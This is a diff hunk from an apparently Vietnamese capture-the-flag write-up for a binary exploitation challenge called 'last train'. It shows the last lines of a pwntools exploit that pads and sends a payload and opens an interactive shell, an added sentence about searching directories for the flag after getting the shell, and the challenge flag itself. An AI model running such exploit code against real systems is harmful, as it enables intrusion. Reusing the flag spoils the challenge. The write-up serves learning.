@@ -131,6 +131,6 @@ payload = payload.ljust(80, b"\x00")
 p.send(payload)
 p.interactive()
  ```
+ Sau khi có được shell thì mình dò từng thư mục để tìm flag.
 ![image](/images/post/2026/12/last-train-1797159545825-4i7nb.png)
 flag: `W1{l4st_tr41n_hhn_wr4par0und}`
-
